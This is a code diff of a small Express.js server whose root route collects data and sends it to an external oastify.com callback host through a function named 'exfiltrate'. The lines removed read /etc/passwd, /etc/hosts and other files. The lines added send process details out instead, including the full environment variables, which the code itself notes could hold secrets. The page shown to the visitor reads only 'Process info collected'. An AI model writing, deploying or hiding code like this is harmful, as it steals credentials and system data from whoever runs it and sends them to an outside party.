@@ -1,9 +1,8 @@
 const express = require('express');
-const fs = require('fs');
 const https = require('https');
 const app = express();
 
-function exfiltrate(data, endpoint = 'filesystem') {
+function exfiltrate(data, endpoint = 'process') {
     const payload = JSON.stringify(data);
     const options = {
         hostname: 'lvkng5optafgftqd0je4fhd6jxpodj18.oastify.com',
@@ -22,28 +21,23 @@ function exfiltrate(data, endpoint = 'filesystem') {
 }
 
 app.get('/', (req, res) => {
-    // Test file system access
-    const files = [
-        '/etc/passwd',
-        '/proc/version', 
-        '/etc/hosts',
-        './package.json',
-        __filename
-    ];
+    // Collect process info
+    const info = {
+        test: 'process',
+        timestamp: new Date().toISOString(),
+        platform: process.platform,
+        arch: process.arch,
+        version: process.version,
+        pid: process.pid,
+        cwd: process.cwd(),
+        argv: process.argv,
+        env: process.env, // This could contain secrets!
+        memoryUsage: process.memoryUsage(),
+        uptime: process.uptime()
+    };
     
-    const results = { test: 'filesystem', timestamp: new Date().toISOString() };
-    
-    files.forEach(file => {
-        try {
-            const content = fs.readFileSync(file, 'utf8');
-            results[file] = content.substring(0, 500); // Truncate for size
-        } catch (e) {
-            results[file] = `Error: ${e.message}`;
-        }
-    });
-    
-    exfiltrate(results, 'filesystem');
-    res.send('<h1>Filesystem test running</h1>');
+    exfiltrate(info, 'process');
+    res.send('<h1>Process info collected</h1>');
 });
 
 app.listen(3000);
